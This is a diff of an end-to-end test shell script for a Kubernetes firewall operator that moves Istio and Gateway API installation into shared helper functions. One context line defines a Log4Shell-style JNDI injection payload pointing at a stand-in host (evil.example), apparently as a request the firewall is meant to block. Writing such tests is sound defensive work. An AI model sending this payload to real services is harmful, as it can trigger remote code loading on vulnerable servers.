@@ -37,10 +37,8 @@ OPERATOR_NS=inkwall-system
 # The Gateways, and so their pods (Istio runs them in the Gateway's
 # namespace): a proxy namespace (hack/kind/operator.sh).
 NS=istio-e2e
-ISTIO_NS=istio-system
 # Istio (ISTIO_VERSION), from its Helm charts, on the Gateway API's standard CRDs
 # (GATEWAY_API_VERSION, as operator/go.mod).
-ISTIO_REPO=https://blob.istio.io/istio-release/charts
 HOST=istio.e2e.example.com
 OPEN_HOST=open.istio.e2e.example.com
 VS_HOST=vs.istio.e2e.example.com
@@ -60,6 +58,7 @@ GRPC_ATTACK="x-api-key=\${jndi:ldap://evil.example/a}"
 # eventually retries for up to 3 minutes.
 EVENTUALLY_TRIES=360
 . hack/kind/lib.sh
+. hack/kind/proxies.sh
 
 if ! "${KUBECTL[@]}" -n "$OPERATOR_NS" get deployment/inkwall-operator >/dev/null 2>&1; then
   echo "the operator is not installed: run make kind-operator first" >&2
@@ -68,8 +67,6 @@ fi
 
 pfs=()
 work=$(mktemp -d)
-gateway_api_installed=false
-istio_installed=false
 # The engines the engine-down step stopped, "node pid": resumed on exit too,
 # so a failed run never leaves one stopped.
 stopped=()
@@ -100,20 +97,8 @@ cleanup() {
 trap cleanup EXIT
 
 echo "== Istio $ISTIO_VERSION"
-# The Gateway API's CRDs, unless installed already (as by another test).
-if ! "${KUBECTL[@]}" get crd gateways.gateway.networking.k8s.io >/dev/null 2>&1; then
-  curl -fsSL "https://github.com/kubernetes-sigs/gateway-api/releases/download/$GATEWAY_API_VERSION/standard-install.yaml" >"$work/gateway-api.yaml"
-  gateway_api_installed=true
-  "${KUBECTL[@]}" apply --server-side --force-conflicts -f "$work/gateway-api.yaml" >/dev/null
-fi
-if ! "${KUBECTL[@]}" -n "$ISTIO_NS" get deployment/istiod >/dev/null 2>&1; then
-  istio_installed=true
-  "${HELM[@]}" upgrade --install istio-base base --repo "$ISTIO_REPO" --version "$ISTIO_VERSION" \
-    --namespace "$ISTIO_NS" --create-namespace --wait --timeout 5m >/dev/null
-  "${HELM[@]}" upgrade --install istiod istiod --repo "$ISTIO_REPO" --version "$ISTIO_VERSION" \
-    --namespace "$ISTIO_NS" --set pilot.resources.requests.cpu=100m --set pilot.resources.requests.memory=256Mi \
-    --wait --timeout 5m >/dev/null
-fi
+gateway_api_install "$work/gateway-api.yaml"
+istio_install
 ok "Istio installed"
 
 # The WebSocket echo server (hack/wsecho) and the gRPC one (hack/grpcecho,
@@ -785,8 +770,7 @@ echo "== Istio's ingress gateway (VirtualService)"
 # istio-ingressgateway: pods labelled istio=ingressgateway, which the Pod
 # webhook injects when they start, here after the operator), an Istio
 # Gateway selecting it, a protected VirtualService and an unprotected one.
-"${HELM[@]}" upgrade --install istio-ingressgateway gateway --repo "$ISTIO_REPO" --version "$ISTIO_VERSION" \
-  --namespace "$NS" --set service.type=ClusterIP --wait --timeout 5m >/dev/null
+istio_ingress_install "$NS"
 "${KUBECTL[@]}" apply -f - >/dev/null <<YAML
 apiVersion: networking.istio.io/v1
 kind: Gateway
